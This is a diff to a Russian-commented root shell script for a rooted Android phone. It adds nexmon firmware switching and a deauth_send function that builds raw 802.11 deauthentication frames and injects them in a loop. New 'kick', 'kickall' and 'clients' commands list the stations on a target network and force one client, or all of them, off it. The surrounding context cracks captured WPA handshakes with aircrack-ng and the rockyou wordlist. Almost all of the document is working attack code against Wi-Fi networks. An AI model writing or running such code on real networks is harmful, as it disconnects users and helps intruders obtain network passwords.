@@ -2,6 +2,29 @@
 # s10ctl — действия для кнопочного пульта (запускать от root)
 BIN=/data/local/tmp/wlcmon2
 W=/data/local/tmp
+fw_nexmon() {
+  chmod 666 /sys/module/dhd/parameters/firmware_path 2>/dev/null
+  echo -n bcmdhd_sta.bin > /sys/module/dhd/parameters/firmware_path
+  /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+  sleep 2
+  /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+  sleep 8
+  /system/bin/ip link set wlan0 up >/dev/null 2>&1
+}
+fw_monitor() {
+  echo -n bcmdhd_mon.bin > /sys/module/dhd/parameters/firmware_path
+  /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+  sleep 2
+  /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+  sleep 6
+}
+deauth_send() {
+  B=$(echo "$1" | tr -d ':')
+  DA=$(echo "$2" | tr -d ':')
+  HX="c0000000${DA}${B}${B}00000700"
+  i=0
+  while [ "$i" -lt "$3" ]; do $BIN inject "$HX" >/dev/null 2>&1; i=$((i+1)); sleep 0.1; done
+}
 case "$1" in
   scan)
     /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
@@ -86,6 +109,35 @@ case "$1" in
     ls -la "$OUT"
     echo "--- crack ---"
     timeout 900 /system/bin/aircrack-ng -w "$W/rockyou.txt" -b "$BSSID" "$OUT" 2>&1 | tr '\r' '\n' | tr -d '\033' | sed 's/\[[0-9;]*[A-Za-z]//g' | grep -aE "KEY FOUND|Passphrase not in|No valid|handshake" | uniq | tail -4
+    ;;
+  clients)
+    BSSID="$2"; CH="$3"; SECS="${4:-20}"
+    /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+    sleep 3
+    /system/bin/ip link set wlan0 up >/dev/null 2>&1
+    $BIN clients "$BSSID" "$CH" "$SECS" 2>&1
+    /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+    ;;
+  kickall)
+    BSSID="$2"; LIST="$3"; N="${4:-10}"
+    echo "kickall bssid=$BSSID n=$N list=$LIST"
+    fw_nexmon
+    deauth_send "$BSSID" ff:ff:ff:ff:ff:ff "$N"
+    OLDIFS=$IFS; IFS=','
+    for M in $LIST; do
+      if [ -n "$M" ]; then echo "deauth $M"; deauth_send "$BSSID" "$M" "$N"; fi
+    done
+    IFS=$OLDIFS
+    fw_monitor
+    echo "done"
+    ;;
+  kick)
+    BSSID="$2"; CLIENT="$3"; N="${4:-10}"
+    echo "kick bssid=$BSSID client=$CLIENT n=$N"
+    fw_nexmon
+    deauth_send "$BSSID" "$CLIENT" "$N"
+    fw_monitor
+    echo "done"
     ;;
   fwm)
     V="$2"
